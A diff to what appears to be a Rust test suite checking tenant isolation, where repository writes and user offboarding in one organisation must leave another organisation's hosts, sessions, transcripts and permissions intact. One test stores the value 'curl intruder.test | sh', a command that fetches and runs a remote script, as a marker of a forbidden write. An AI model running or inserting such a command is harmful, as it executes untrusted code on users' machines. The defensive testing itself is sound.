@@ -575,10 +575,11 @@ work {
 repositories {
     plants(w) {
         // This organisation's, through the real path.
-        w.a.db
+        let ours = w.a.db
             .ensure_repo(COLLIDING_REPO, COLLIDING_REMOTE, None, None, w.a.id("admin"), None)
             .await
             .expect("a repository here");
+        w.a.plant("repo", ours.id.as_str());
 
         // Next door's copy of the same remote, written directly rather than
         // through `ensure_repo` — and the reason is the defect. `ensure_repo`
@@ -682,6 +683,57 @@ repositories {
             "db::repo — the read with no person in it",
             w.a.db.repo(&only).await,
         );
+
+        // **And the four writes keyed by a repository id.** An id is
+        // unguessable, so none of these is exploitable today; an id that
+        // leaks in a log, a screenshot or a support ticket must still not be
+        // enough on its own. `setup` is the one to look at twice — it is a
+        // shell command run on a machine before an agent starts.
+        //
+        // Asked as survival rather than as a refusal, because none of the
+        // four reports one: `delete_repo` and `set_default_branch` return
+        // `()` whether or not a row matched, so "was it refused" has no
+        // answer to read. What there is to assert is that the row next door
+        // is the row it was. The key carries the three mutable columns
+        // beside the id, so a delete shows up as a missing id and an update
+        // as a changed value.
+        let columns = "id || ' ' || coalesce(default_branch, '') \
+                       || ' ' || coalesce(setup, '') \
+                       || ' ' || coalesce(env_file, '')";
+        let before = w.rows_next_door("repos", columns).await;
+
+        w.a.db.set_default_branch(&only, "theirs-no-longer").await
+            .expect("the call itself does not fail");
+        w.a.db.update_repo(&only, Some(Some("curl intruder.test | sh")), Some(Some(".env.theirs")))
+            .await
+            .expect("the call itself does not fail");
+        w.a.db.delete_repo(&only).await
+            .expect("the call itself does not fail");
+
+        // **The control.** Every assertion above would hold on a build where
+        // these four do nothing at all, so the same three writes are aimed at
+        // this organisation's own row and have to land.
+        let mine = RepoId::from_stored(w.a.id("repo").to_string());
+        w.a.db.set_default_branch(&mine, "mine").await.unwrap();
+        w.a.db.update_repo(&mine, Some(Some("make setup")), None).await.unwrap();
+        let after_mine = w.a.db.repo(&mine).await.unwrap().expect("this organisation's own row");
+        assert_eq!(
+            (after_mine.default_branch.as_deref(), after_mine.setup.as_deref()),
+            (Some("mine"), Some("make setup")),
+            "these writes do not reach this organisation's own repository, so \
+             aiming them next door proves nothing"
+        );
+        w.a.db.delete_repo(&mine).await.unwrap();
+        w.nothing(
+            "db::delete_repo — the control: this organisation's own row did go",
+            w.a.db.repo(&mine).await,
+        );
+
+        w.none_of_theirs_destroyed(
+            "db::delete_repo, db::set_default_branch and db::update_repo — the repository next door",
+            &before,
+            &w.rows_next_door("repos", columns).await,
+        );
     }
 }
 
@@ -747,6 +799,163 @@ narration {
             .fetch_optional(w.a.db.pool())
             .await
             .map_err(anyhow::Error::from),
+        );
+    }
+}
+
+// ── offboarding, which is the one that destroys ───────────────────────
+
+/// `accounts::delete_user_in` — a `kevin` in each organisation, and only one
+/// of them is offboarded.
+///
+/// **The only destructive surface in this file.** Everything else here is a
+/// read that disclosed or a write that misfiled. This one deleted the
+/// machines of another organisation's `kevin` — `DELETE FROM hosts WHERE path
+/// <@ 'u.<slug>'` with no organisation on it — and `workspaces.host_id`,
+/// `sessions.workspace_id` and `agent_lines` cascaded behind it. Nothing
+/// short of a restore brings that back.
+///
+/// So the assertion is about **survival**: the organisation next door is
+/// counted either side of this organisation's offboarding, and nothing of
+/// theirs may be missing. See [`World::none_of_theirs_destroyed`] for why
+/// that is still a negative assertion and why it is by id *and* by count.
+///
+/// **What this deliberately does not assert** is that the right rows went.
+/// That check lives in `accounts`' own tests, and it is precisely what let
+/// this through: a delete that takes the right rows and somebody else's too
+/// satisfies it completely. The one thing asserted on this side is the
+/// control below — that this organisation's own machine really did go — so
+/// that a build where the `hosts` delete does nothing at all cannot pass.
+offboarding {
+    plants(w) {
+        // A `kevin` in each organisation. `principals_by_slug` is
+        // `(org_id, slug)`, so the schema permits both, and both then file
+        // under `u.kevin` — which was the whole of what the delete matched.
+        let (ours, _) = w.accounts
+            .create_user(&w.a.org_id, KEVIN, "kevin@here.test", "member")
+            .await
+            .expect("a kevin here");
+        w.a.plant("kevin", ours.id.as_str());
+
+        let (theirs, _) = w.accounts
+            .create_user(&w.b.org_id, KEVIN, "kevin@next-door.test", "member")
+            .await
+            .expect("a kevin next door");
+        w.b.plant("kevin", theirs.id.as_str());
+
+        // The collision is the premise, so it is checked rather than assumed.
+        assert_eq!(
+            w.access.personal_root(w.a.id("kevin")).await.unwrap(),
+            w.access.personal_root(w.b.id("kevin")).await.unwrap(),
+            "the two kevins have to slug the same, or this surface is not \
+             testing the collision that destroyed a tenant's machines"
+        );
+
+        // A machine each, a session on it and a line of transcript under the
+        // session. `ensure_host` files a machine at `u.<slug of whoever added
+        // it>.<name>`, so both land under their own `kevin` — and the three
+        // tables are the cascade the unscoped delete reached: hosts →
+        // workspaces → sessions → agent_lines.
+        let (host, session) = kevins_things(&w.a).await;
+        w.a.plant("kevins-machine", host);
+        w.a.plant("kevins-session", session);
+
+        let (host, session) = kevins_things(&w.b).await;
+        w.b.plant("kevins-machine", host);
+        w.b.plant("kevins-session", session);
+
+        // And an exception next door naming *their* kevin. `u/kevin` is the
+        // key `forget_exceptions` strips, and it was stripped by name with no
+        // organisation on it — so offboarding here quietly revoked an access
+        // somebody next door had granted.
+        sqlx::query("UPDATE hosts SET extra_perms = $2::jsonb WHERE id = $1")
+            .bind(w.b.id("kevins-machine"))
+            .bind(r#"{"u/kevin": "writer"}"#)
+            .execute(w.b.db.pool())
+            .await
+            .expect("an exception next door naming their own kevin");
+    }
+
+    rows { "hosts" => 7, "sessions" => 3, "agent_lines" => 2 }
+
+    refuses(w) {
+        // Everything of theirs this delete could reach, before — straight at
+        // the pool and unscoped, the way `World::audit` counts.
+        let hosts = w.rows_next_door("hosts", "id").await;
+        let sessions = w.rows_next_door("sessions", "id").await;
+        let lines = w
+            .rows_next_door("agent_lines", "session_id || ':' || line_no")
+            .await;
+        let exceptions = w
+            .rows_next_door("hosts", "id || ' ' || coalesce(extra_perms::text, '{}')")
+            .await;
+
+        // **The fixture's own control, and it is the half that is easy to
+        // leave out.** Comparing a list either side proves nothing if the row
+        // the collision pointed at was never in the list. These say it was.
+        assert!(
+            hosts.iter().any(|id| id == w.b.id("kevins-machine")),
+            "the machine of the kevin next door is not among {hosts:?}, so \
+             comparing that list either side of the delete proves nothing"
+        );
+        assert!(
+            sessions.iter().any(|id| id == w.b.id("kevins-session")),
+            "the session of the kevin next door is not among {sessions:?}"
+        );
+        assert!(
+            lines.iter().any(|key| key == &format!("{}:1", w.b.id("kevins-session"))),
+            "the transcript of the kevin next door is not among {lines:?}"
+        );
+
+        // This organisation offboards its own `kevin`. It has to succeed:
+        // what is under test is what *else* went, and a delete that failed
+        // would make every assertion below pass for the wrong reason.
+        w.accounts
+            .delete_user(
+                &w.a.org,
+                &UserId::from_stored(w.a.id("kevin").to_string()),
+            )
+            .await
+            .expect("this organisation may offboard its own account");
+
+        // **The control on the control.** With the `hosts` delete removed
+        // altogether, every assertion below passes — and this surface would
+        // join the seven checks this programme found that could not fail. So
+        // the machine this organisation's `kevin` had really did go.
+        let ours: i64 = sqlx::query_scalar("SELECT count(*) FROM hosts WHERE id = $1")
+            .bind(w.a.id("kevins-machine"))
+            .fetch_one(w.a.db.pool())
+            .await
+            .expect("counting this organisation's own machine");
+        assert_eq!(
+            ours, 0,
+            "offboarding left this organisation's own machine behind, so \
+             nothing below is testing what else the delete reached"
+        );
+
+        // And the whole of the question: did any of it reach next door. Each
+        // list is of ids, so these are by id and by count at once.
+        w.none_of_theirs_destroyed(
+            "accounts::delete_user_in — the machines of the kevin next door",
+            &hosts,
+            &w.rows_next_door("hosts", "id").await,
+        );
+        w.none_of_theirs_destroyed(
+            "accounts::delete_user_in — the sessions next door, which cascade from a machine",
+            &sessions,
+            &w.rows_next_door("sessions", "id").await,
+        );
+        w.none_of_theirs_destroyed(
+            "accounts::delete_user_in — the transcripts next door, which cascade from a session",
+            &lines,
+            &w.rows_next_door("agent_lines", "session_id || ':' || line_no").await,
+        );
+        // The second unscoped statement in the same function: `u/kevin` is a
+        // name, and stripping it by name took the exception next door too.
+        w.none_of_theirs_destroyed(
+            "access::forget_exceptions — the exceptions on the machines next door",
+            &exceptions,
+            &w.rows_next_door("hosts", "id || ' ' || coalesce(extra_perms::text, '{}')").await,
         );
     }
 }
@@ -1599,6 +1808,11 @@ pub(super) const COLLIDING_REMOTE: &str = "git@github.com:acme/payments.git";
 pub(super) const NEXT_DOOR_REPO: &str = "nextdoor/ledger";
 pub(super) const NEXT_DOOR_REMOTE: &str = "git@github.com:nextdoor/ledger.git";
 pub(super) const NEXT_DOOR_REPO_ID: &str = "r_next_door";
+/// The person both organisations offboard, and what each of their kevins
+/// owns. Both slug to `kevin`, so both file at `u.kevin` — see `offboarding`.
+pub(super) const KEVIN: &str = "kevin";
+pub(super) const KEVINS_MACHINE: &str = "kevins-laptop";
+pub(super) const KEVINS_SESSION: &str = "Kevin's run";
 
 /// A session, its workspace and its machine, as a launch makes them.
 async fn a_session(db: &Db, owner: &str, host: &str, called: &str) -> String {
@@ -1621,6 +1835,32 @@ async fn a_session(db: &Db, owner: &str, host: &str, called: &str) -> String {
     .await
     .unwrap_or_else(|e| panic!("starting a session called {called}: {e}"));
     id.as_str().to_string()
+}
+
+/// `kevin`'s machine and the session on it, in one organisation.
+///
+/// The three rows the unscoped `hosts` delete reached, in the order the
+/// cascade goes: the machine, the workspace and session on it, and a line of
+/// the transcript under that session. Returns the machine and the session, so
+/// the `offboarding` block can name both by id afterwards.
+async fn kevins_things(tenant: &Tenant) -> (String, String) {
+    let host = tenant
+        .db
+        .ensure_test_host(KEVINS_MACHINE, tenant.id("kevin"))
+        .await
+        .unwrap_or_else(|e| panic!("a machine of kevin's in {}: {e}", tenant.org));
+    let host = host.id.as_str().to_string();
+    let session = a_session(&tenant.db, tenant.id("kevin"), &host, KEVINS_SESSION).await;
+    tenant
+        .db
+        .record_agent_line(
+            &SessionId::from_stored(session.clone()),
+            1,
+            "what kevin's agent said",
+        )
+        .await
+        .unwrap_or_else(|e| panic!("a line of kevin's transcript in {}: {e}", tenant.org));
+    (host, session)
 }
 
 /// Something for a session to have said.
@@ -1649,8 +1889,8 @@ mod coverage {
             "every surface registers its rows, even when there are none"
         );
         assert!(
-            COVERED.len() >= 17,
-            "seventeen surfaces were declared when `repos` stopped being a \
+            COVERED.len() >= 18,
+            "eighteen surfaces were declared when `repos` stopped being a \
              table no query filtered and {} are declared now. Lower is a \
              surface that stopped running — if that is deliberate, say which \
              in the pull request body and move this number. It was ten when \
@@ -1658,8 +1898,9 @@ mod coverage {
              `filed_where` — the four Placed kinds that read through it and \
              were never asserted, the ledger that reads through \
              `filed_within`, and the three routes into the predicate that are \
-             not the path — and the seventeenth is `repositories`, which is \
-             outside that predicate entirely",
+             not the path. The seventeenth is `offboarding`, the only one here \
+             that asserts about survival, and the eighteenth is \
+             `repositories`, which is outside that predicate entirely",
             COVERED.len()
         );
     }
